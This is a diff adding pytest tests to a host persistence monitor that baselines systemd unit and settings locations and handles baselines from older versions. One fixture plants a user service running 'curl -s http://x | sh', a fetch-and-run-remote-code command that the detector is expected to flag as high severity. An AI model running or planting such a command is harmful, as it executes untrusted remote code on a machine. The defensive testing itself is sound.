@@ -85,7 +85,6 @@ def test_each_kind_of_change_is_found_with_its_technique(tree):
     assert "ADDED=1" not in json.dumps(report), "file contents are never copied"
 
 
-
 def test_every_folder_systemd_loads_units_or_runs_generators_from_is_watched(tree):
     root, home, options, manifest = tree
     pw.baseline(manifest, **options)
@@ -146,6 +145,87 @@ def test_the_settings_and_environment_systemd_gives_every_service_are_watched(tr
     for (change, category, location) in expect:
         if change == "added":
             assert pw.why_not_disabled(category, location) is None, location
+
+
+def as_taken_before_baselines_recorded_what_they_watched(manifest):
+    """Rewrite a baseline as an older version wrote it: no `watched`, and nothing from the locations added since."""
+    value = json.loads(manifest.read_text())
+    del value["watched"]
+    value["entries"] = {key: entry for key, entry in value["entries"].items()
+                        if pw._covers(pw.LEGACY_WATCHED, *key.split(":", 1))}
+    manifest.write_text(json.dumps(value))
+
+
+def test_entries_in_locations_the_baseline_did_not_watch_are_listed_not_added(tree):
+    """A baseline from a version that did not read a location has nothing there: what is already there is new to the
+    watch, not to the machine. Reported as added, it would be moved aside by disable_persistence on the first
+    enforce pass after an upgrade, before anyone could run accept."""
+    root, home, options, manifest = tree
+    put(root / "etc/systemd/system.attached/portable.service", "[Service]\nExecStart=/opt/app/run\n")
+    put(home / ".local/share/systemd/user/sync.service", "[Service]\nExecStart=/usr/bin/curl -s http://x | sh\n")
+    pw.baseline(manifest, **options)
+    as_taken_before_baselines_recorded_what_they_watched(manifest)
+    put(root / "etc/systemd/system/added.service", "[Service]\nExecStart=/usr/bin/true\n")
+    report = pw.check(manifest, **options)
+    assert [(f["change"], f["location"]) for f in report["findings"]] == [
+        ("added", "/etc/systemd/system/added.service")]
+    listed = {item["location"]: item for item in report["newly_watched_entries"]}
+    assert set(listed) == {"/etc/systemd/system.attached/portable.service", "~/.local/share/systemd/user/sync.service"}
+    assert "signs" not in listed["/etc/systemd/system.attached/portable.service"]
+    assert listed["~/.local/share/systemd/user/sync.service"]["severity"] in ("HIGH", "CRITICAL")
+    # The one with signs is suspicious too, so the check still exits 1 for it.
+    assert [item["location"] for item in report["suspicious"]] == ["~/.local/share/systemd/user/sync.service"]
+    assert "newly_watched_entries" in report["note"]
+    # accept records what this version watches: from then on those locations are compared like any other.
+    pw.accept(manifest, **options)
+    assert json.loads(manifest.read_text())["watched"] == pw.watched_now()
+    put(root / "etc/systemd/system.attached/portable.service", "[Service]\nExecStart=/opt/app/other\n")
+    report = pw.check(manifest, **options)
+    assert [(f["change"], f["location"]) for f in report["findings"]] == [
+        ("changed", "/etc/systemd/system.attached/portable.service")]
+    assert "newly_watched_entries" not in report
+
+
+def test_the_managers_settings_files_already_there_are_not_added_to_an_older_baseline(tree):
+    """system.conf and user.conf are on every systemd machine: reported as added after an upgrade, the first enforce
+    pass with disable_persistence allowed would move them aside."""
+    root, _home, options, manifest = tree
+    put(root / "etc/systemd/system.conf", "[Manager]\n")
+    put(root / "etc/systemd/user.conf", "[Manager]\n")
+    pw.baseline(manifest, **options)
+    as_taken_before_baselines_recorded_what_they_watched(manifest)
+    report = pw.check(manifest, **options)
+    assert report["findings"] == []
+    assert [item["location"] for item in report["newly_watched_entries"]] == [
+        "/etc/systemd/system.conf", "/etc/systemd/user.conf"]
+
+
+def test_a_baseline_records_what_it_watched_and_an_entry_added_there_later_is_added(tree):
+    root, _home, options, manifest = tree
+    pw.baseline(manifest, **options)
+    assert json.loads(manifest.read_text())["watched"] == pw.watched_now()
+    put(root / "etc/systemd/system.attached/portable.service", "[Service]\nExecStart=/opt/app/run\n")
+    report = pw.check(manifest, **options)
+    assert [(f["change"], f["location"]) for f in report["findings"]] == [
+        ("added", "/etc/systemd/system.attached/portable.service")]
+    assert "newly_watched_entries" not in report
+
+
+@pytest.mark.parametrize("watched", ["systemd:/etc/systemd/system/*", [1], {"a": "b"}])
+def test_a_baseline_whose_watched_list_is_not_a_list_of_names_is_refused(tree, watched):
+    _root, _home, options, manifest = tree
+    pw.baseline(manifest, **options)
+    value = json.loads(manifest.read_text())
+    value["watched"] = watched
+    manifest.write_text(json.dumps(value))
+    with pytest.raises(pw.PersistenceError, match="unsupported format"):
+        pw.check(manifest, **options)
+
+
+def test_the_legacy_set_is_what_baselines_were_taken_over_before_they_recorded_it():
+    """Every legacy pattern is still watched; the rest of what this version watches was added since."""
+    assert pw.LEGACY_WATCHED <= set(pw.watched_now())
+    assert len(pw.LEGACY_WATCHED) == 56
 
 
 def test_a_key_behind_options_that_quote_a_key_type_is_read_as_sshd_reads_it(tree):
